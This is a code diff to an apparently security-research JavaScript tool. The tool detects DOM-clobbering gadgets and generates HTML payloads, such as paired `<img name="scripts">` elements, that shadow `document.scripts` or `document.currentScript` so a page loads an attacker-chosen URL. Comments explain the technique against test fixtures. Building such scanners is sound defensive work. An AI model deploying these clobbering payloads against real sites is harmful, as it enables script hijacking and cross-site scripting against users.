@@ -251,6 +251,47 @@ function dataCarrierFor(name, chains) {
   }).join("\n");
 }
 
+// A name whose reads are rooted at `document` needs a non-anchor shape. The
+// read chains are attributed to the candidate name by propertyReads, which
+// strips the `document.` root, so the root has to be recovered from the source.
+//
+// `documentRootedNames` returns every name the page reads through `document`
+// — directly (`document.X`) or through an alias bound to the document object
+// (`var doc = document; doc.X`). Those are the clobberable primitives an
+// `<img name=...>` (or, for a typed collection, a same-typed element) answers:
+// the document's named collection is what resolves them, not a window global,
+// so an anchor's `name` attribute never reaches them and the anchor/form shapes
+// cannot satisfy the read.
+//
+// Cached: the page source is fixed for the whole scan.
+let documentRootedCache = null;
+function documentRootedNames(source) {
+  if (documentRootedCache && source === documentRootedCache.source) {
+    return documentRootedCache.names;
+  }
+  const names = new Set();
+  if (source) {
+    const code = source.replace(/<!--[\s\S]*?-->/g, " ");
+    // `var doc = document` binds an alias to the document object itself.
+    const docAliases = new Set();
+    const aliasPattern = /\b(?:var|let|const)\s+([A-Za-z_$][\w$]*)\s*=\s*document\s*(?:;|\)|\|\||\n|$)/g;
+    let match;
+    while ((match = aliasPattern.exec(code)) !== null) docAliases.add(match[1]);
+    // `document.X` and `<documentAlias>.X`.
+    const readPattern = /\b([A-Za-z_$][\w$]*)\s*\.\s*([A-Za-z_$][\w$]*)/g;
+    while ((match = readPattern.exec(code)) !== null) {
+      const [, base, name] = match;
+      if (base === "document" || docAliases.has(base)) names.add(name);
+    }
+  }
+  documentRootedCache = { source, names };
+  return names;
+}
+
+function needsImgShape(name) {
+  return documentRootedNames(pageSource).has(name);
+}
+
 function formFor(name, chains) {
   // One-level reads `name.prop` -> a single <form id="name"> whose named
   // controls answer `name.prop` directly.
@@ -301,6 +342,48 @@ function candidateFor(name, readInfo) {
   // No observed reads: the name serves as a truthiness gate, where any
   // element works and the anchor is the cheapest.
   if (!props.length) return anchorFor(name);
+
+  // Document-rooted names (`currentScript`, `scripts`) are answered by an
+  // element in the document's collection, not a window global: the page reads
+  // them as `document.currentScript` / `document.scripts`, and only an element
+  // the document's collection resolves reaches them. The element carries `src`
+  // (the URL sink value) plus a `data-*` attribute for every `dataset.*` read,
+  // so `currentScript.dataset.embed` is satisfied by `data-embed`.
+  //
+  // One carrier vs two:
+  //   - A *named-access* read (`document.currentScript`, resolved through the
+  //     document's named element collection) needs a single `<img name=...>`:
+  //     any element joins the named collection, so one carrier answers it.
+  //   - A *collection* read (`document.scripts`, indexed as
+  //     `scripts[scripts.length - 1]`) needs TWO same-named carriers. With one,
+  //     the IDL `document.scripts` HTMLCollection (script elements only) wins
+  //     and the page's own inline script stays the last member. With two
+  //     `<img name="scripts">`, the document's *named* element collection
+  //     shadows the IDL property, so `document.scripts` becomes the named
+  //     HTMLCollection whose last member is the attacker img (chain_08). The
+  //     fixture's own payload uses exactly this two-`<img>` shape.
+  //
+  // A collection read is recognised by a `.length` chain on the name (the page
+  // indexes `scripts[scripts.length - 1]`); `currentScript` is never read with
+  // `.length`, so it keeps the single-carrier shape.
+  if (needsImgShape(name)) {
+    const dataAttrs = nameChains
+      .filter(chain => chain.split(".").includes("dataset"))
+      .map(chain => {
+        // `currentScript.dataset.embed` -> the leaf is `embed`; the element's
+        // attribute is `data-embed`. A chain that already carries a `data-*`
+        // leaf keeps it verbatim.
+        const leaf = chain.split(".").pop();
+        return leaf.startsWith("data-") ? leaf : `data-${leaf}`;
+      });
+    const uniqueAttrs = [...new Set(dataAttrs)]
+      .map(attr => ` ${attr}="${escapeAttribute(candidateHref)}"`).join("");
+    const carrier =
+      `<img name="${escapeAttribute(name)}" src="${escapeAttribute(candidateHref)}"${uniqueAttrs}>`;
+    const isCollectionRead = nameChains.some(chain =>
+      chain.split(".").pop() === "length");
+    return isCollectionRead ? `${carrier}\n${carrier}` : carrier;
+  }
 
   // Split the reads into those the anchor's own reflected IDL attributes can
   // answer (possibly at any depth) and those that need a named shape.
@@ -373,12 +456,42 @@ function propertyReads(source, names) {
   // fixture's own reads are invisible: chain_07 reads UMEDITOR_CONFIG only
   // through `cfg`, so the shape selector would see no reads and inject an
   // anchor that cannot answer `cfg.plugins.autoload`.
+  //
+  // Two alias forms are recognised:
+  //   - `var x = window.X` (and `|| default`) — the candidate is a window
+  //     global reached through a local.
+  //   - `var x = document.X` (and `|| default`, and `var x = doc.X` where
+  //     `doc` is itself `var doc = document`) — the candidate is a
+  //     document-rooted name (`currentScript`, `scripts`). chain_08 reads
+  //     `document.scripts` only through `var scripts = doc.scripts`, so
+  //     without this form the `scripts.length` read is invisible and the
+  //     shape selector cannot tell the read needs an <img> collection.
   const aliases = new Map(); // alias -> candidate name
-  const aliasPattern = /\b(?:var|let|const)\s+([A-Za-z_$][\w$]*)\s*=\s*window\.([A-Za-z_$][\w$]*)(?:\s*\|\||\s*;|\s*\)|\s*$)/g;
+  // The right-hand side may be `window.X`, `document.X`, or a call whose first
+  // argument is one of those (`document.currentScript ||
+  // document.querySelector(...)`). The lookahead accepts a following `(` so
+  // chain_09's `var cs = document.currentScript || document.querySelector(...)`
+  // binds `cs` to `currentScript`; without it the `cs.dataset.embed` read is
+  // misattributed to the local `dataset` candidate instead.
+  const aliasPattern = /\b(?:var|let|const)\s+([A-Za-z_$][\w$]*)\s*=\s*(?:window|document)\.([A-Za-z_$][\w$]*)(?=\s*(?:\(|\|\||;|\)|$))/g;
   let aliasMatch;
   while ((aliasMatch = aliasPattern.exec(code)) !== null) {
     const [, alias, name] = aliasMatch;
     if (reads[name] && !aliases.has(alias)) aliases.set(alias, name);
+  }
+  // Document-object aliases: `var doc = document`, so `doc.X` is `document.X`.
+  const docAliases = new Set();
+  const docAliasPattern = /\b(?:var|let|const)\s+([A-Za-z_$][\w$]*)\s*=\s*document\s*(?:;|\)|\|\||\n|$)/g;
+  while ((aliasMatch = docAliasPattern.exec(code)) !== null) docAliases.add(aliasMatch[1]);
+  const docReadPattern = /\b([A-Za-z_$][\w$]*)\s*\.\s*([A-Za-z_$][\w$]*)/g;
+  while ((aliasMatch = docReadPattern.exec(code)) !== null) {
+    const [, base, name] = aliasMatch;
+    if ((base === "document" || docAliases.has(base)) && reads[name] && !aliases.has(name)) {
+      // The candidate is read straight off the document; no alias indirection
+      // is needed, but recording it keeps the shape selector's read set
+      // complete when the page also uses a local (`var scripts = doc.scripts`).
+      aliases.set(name, name);
+    }
   }
 
   // Pass 2: dotted reads. A chain is rooted at the first segment that names a
@@ -388,6 +501,12 @@ function propertyReads(source, names) {
   // whose head is a tracked alias is rewritten to the candidate name. When no
   // segment names a candidate the chain is attributed to its last segment, as
   // before.
+  //
+  // An alias head takes precedence over a candidate root: `cs.dataset.embed`
+  // with `cs` an alias for `currentScript` and `dataset` also a candidate must
+  // record `currentScript.dataset.embed`, because the read is rooted at the
+  // clobbered global `currentScript`, not at the local `dataset` binding. The
+  // alias is the binding the page actually dereferenced first.
   const pattern = /\b([A-Za-z_$][\w$]*(?:\s*\.\s*[A-Za-z_$][\w$]*)*)\s*\.\s*([A-Za-z_$][\w$]*)/g;
   let match;
   while ((match = pattern.exec(code)) !== null) {
@@ -399,6 +518,16 @@ function propertyReads(source, names) {
       // The alias stands for the candidate, so record the read rooted at it.
       reads[base].add(prop);
       chains[base].add(`${base}.${prop}`);
+      continue;
+    }
+
+    // Multi-segment chain whose head is an alias: rewrite the head to the
+    // candidate and keep the remaining segments as the read chain.
+    if (segments.length > 1 && aliases.has(segments[0])) {
+      const base = aliases.get(segments[0]);
+      const rest = segments.slice(1);
+      reads[base].add(rest[0]);
+      chains[base].add([base, ...rest, prop].join("."));
       continue;
     }
 
